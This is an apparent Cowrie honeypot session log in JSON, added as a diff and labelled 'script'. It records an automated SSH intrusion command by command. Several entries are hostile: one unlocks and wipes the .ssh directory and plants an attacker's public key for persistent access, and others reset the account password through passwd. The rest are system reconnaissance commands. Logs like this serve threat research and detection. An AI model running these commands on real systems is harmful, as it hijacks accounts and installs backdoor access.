@@ -1,0 +1,191 @@
+{
+ "session_id": "cowrie-2e4d6bc71c89-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1751061979.721168,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "cd ~; chattr -ia .ssh; lockr -ia .ssh",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~",
+   "t_start": 1.9566688537597656,
+   "t_enter": 1.9566688537597656,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "cat /proc/cpuinfo | grep name | wc -l",
+   "t_start": 9.547309875488281,
+   "t_enter": 9.547309875488281,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "echo -e \"1234567890\\nd7lQWnNi2eJ6\\nd7lQWnNi2eJ6\"|passwd|bash",
+   "t_start": 11.689777851104736,
+   "t_enter": 11.689777851104736,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "Changing password for dolphinscheduler.\nCurrent password: ",
+   "t_start": 11.690667867660522,
+   "t_enter": 11.690667867660522,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "echo \"1234567890\\nd7lQWnNi2eJ6\\nd7lQWnNi2eJ6\\n\"|passwd",
+   "t_start": 14.261566877365112,
+   "t_enter": 14.261566877365112,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "cat /proc/cpuinfo | grep name | head -n 1 | awk '{print $4,$5,$6,$7,$8,$9;}'",
+   "t_start": 16.386065006256104,
+   "t_enter": 16.386065006256104,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "free -m | grep Mem | awk '{print $2 ,$3, $4, $5, $6, $7}'",
+   "t_start": 18.585954904556274,
+   "t_enter": 18.585954904556274,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "ls -lh $(which ls)",
+   "t_start": 20.67031192779541,
+   "t_enter": 20.67031192779541,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "which ls",
+   "t_start": 20.67053484916687,
+   "t_enter": 20.67053484916687,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "crontab -l",
+   "t_start": 22.773189067840576,
+   "t_enter": 22.773189067840576,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "w",
+   "t_start": 24.97429895401001,
+   "t_enter": 24.97429895401001,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "uname -m",
+   "t_start": 27.014689922332764,
+   "t_enter": 27.014689922332764,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "cat /proc/cpuinfo | grep model | grep name | wc -l",
+   "t_start": 29.141918897628784,
+   "t_enter": 29.141918897628784,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "top",
+   "t_start": 31.36273193359375,
+   "t_enter": 31.36273193359375,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "uname",
+   "t_start": 33.357282876968384,
+   "t_enter": 33.357282876968384,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "uname -a",
+   "t_start": 35.4800660610199,
+   "t_enter": 35.4800660610199,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "whoami",
+   "t_start": 38.24377799034119,
+   "t_enter": 38.24377799034119,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "lscpu | grep Model",
+   "t_start": 40.341148853302,
+   "t_enter": 40.341148853302,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "df -h | head -n 2 | awk 'FNR == 2 {print $2;}'",
+   "t_start": 42.49183702468872,
+   "t_enter": 42.49183702468872,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "script"
+}
